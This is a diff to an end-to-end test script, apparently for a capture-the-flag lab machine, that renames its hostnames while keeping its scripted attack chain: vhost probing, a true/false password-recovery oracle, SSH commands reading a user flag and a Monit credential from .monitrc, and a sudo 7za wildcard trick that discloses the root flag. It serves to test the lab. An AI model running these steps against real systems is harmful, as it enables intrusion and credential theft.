@@ -15,8 +15,8 @@ import requests
 TARGET_IP = os.environ.get("TARGET_IP")
 if not TARGET_IP:
     raise RuntimeError("TARGET_IP must be supplied by the isolated E2E runner")
-MAIN = "http://usage.trytopwn.test"
-EXPECTED_ADMIN_HOST = "admin.usage.trytopwn.test"
+MAIN = "http://usage.ttp"
+EXPECTED_ADMIN_HOST = "admin.usage.ttp"
 ADMIN = None
 EXPECTED_DB = os.environ["EXPECTED_DB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
@@ -70,14 +70,14 @@ def run(cmd, timeout=25, allowed_codes=(0,)):
 ip_entry = session.get("http://" + TARGET_IP + "/", allow_redirects=False, timeout=15)
 assert ip_entry.status_code == 301 and ip_entry.headers.get("Location") == MAIN + "/"
 try:
-    socket.gethostbyname("usage.trytopwn.test")
+    socket.gethostbyname("usage.ttp")
 except OSError:
     pass
 else:
     raise AssertionError("public hostname was pre-mapped before the player discovered the IP redirect")
 with open("/etc/hosts", "a", encoding="utf-8") as hosts:
-    hosts.write("\n" + TARGET_IP + "\tusage.trytopwn.test\n")
-assert socket.gethostbyname("usage.trytopwn.test") == TARGET_IP
+    hosts.write("\n" + TARGET_IP + "\tusage.ttp\n")
+assert socket.gethostbyname("usage.ttp") == TARGET_IP
 print("PASS: literal target IP:80 redirect, followed by the required public hosts mapping", flush=True)
 
 # Discover the separate admin vhost by probing Host values against the same
@@ -85,7 +85,7 @@ print("PASS: literal target IP:80 redirect, followed by the required public host
 def discover_admin_vhost():
     unknown = session.get(
         "http://" + TARGET_IP + "/auth/login",
-        headers={"Host": "unknown.usage.trytopwn.test"},
+        headers={"Host": "unknown.usage.ttp"},
         allow_redirects=False,
         timeout=15,
     )
@@ -120,7 +120,7 @@ home = session.get(MAIN + "/", timeout=15)
 assert home.status_code == 200 and "Daily Blogs" in home.text
 registration = session.get(MAIN + "/registration", timeout=15)
 csrf = token(registration.text)
-email = "player-" + uuid.uuid4().hex[:10] + "@usage.trytopwn.test"
+email = "player-" + uuid.uuid4().hex[:10] + "@usage.ttp"
 created = session.post(
     MAIN + "/registration",
     data={
@@ -139,7 +139,7 @@ print("PASS: normal registration workflow", flush=True)
 forgot = session.get(MAIN + "/forget-password", timeout=15)
 csrf = token(forgot.text)
 baseline_true = post_forgot(email, csrf)
-baseline_false = post_forgot("missing-" + uuid.uuid4().hex + "@usage.trytopwn.test", csrf)
+baseline_false = post_forgot("missing-" + uuid.uuid4().hex + "@usage.ttp", csrf)
 assert is_true(baseline_true) and not is_true(baseline_false)
 print("PASS: normal password recovery exposes a stable true/false response difference", flush=True)
 
@@ -306,12 +306,12 @@ ssh_base = [
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
 ]
-dash_output = run(ssh_base + ["dash@usage.trytopwn.test", "id; cat /home/dash/user.txt; cat /home/dash/.monitrc"])
+dash_output = run(ssh_base + ["dash@usage.ttp", "id; cat /home/dash/user.txt; cat /home/dash/.monitrc"])
 assert EXPECTED_USER in dash_output and "uid=1000(dash)" in dash_output
 monit_match = re.search(r"allow admin:([a-f0-9]{16})", dash_output)
 assert monit_match, "Monit credential not found in dash's real .monitrc"
 dash_root_denial = run(ssh_base + [
-    "dash@usage.trytopwn.test",
+    "dash@usage.ttp",
     "test ! -r /root/root.txt && echo ROOT_FLAG_DENIED",
 ])
 assert "ROOT_FLAG_DENIED" in dash_root_denial, "dash must not read the Root Flag before privilege escalation"
@@ -324,7 +324,7 @@ xander_output = run([
     "-o", "UserKnownHostsFile=/dev/null",
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
-    "xander@usage.trytopwn.test",
+    "xander@usage.ttp",
     "id; sudo -n -l; test ! -r /home/dash/user.txt && echo USER_FLAG_DENIED; test ! -r /root/root.txt && echo ROOT_FLAG_DENIED",
 ])
 assert "uid=1001(xander)" in xander_output and "/usr/bin/7za" in xander_output
@@ -349,7 +349,7 @@ root_output = run([
     "-o", "UserKnownHostsFile=/dev/null",
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
-    "xander@usage.trytopwn.test", root_command,
+    "xander@usage.ttp", root_command,
 ], allowed_codes=(0, 1))
 assert "No more files" in root_output and EXPECTED_ROOT in root_output, "7za warning did not disclose the expected instance Root Flag"
 print("PASS: real sudo 7za 16.02 wildcard/listfile behavior discloses the protected Root Flag", flush=True)
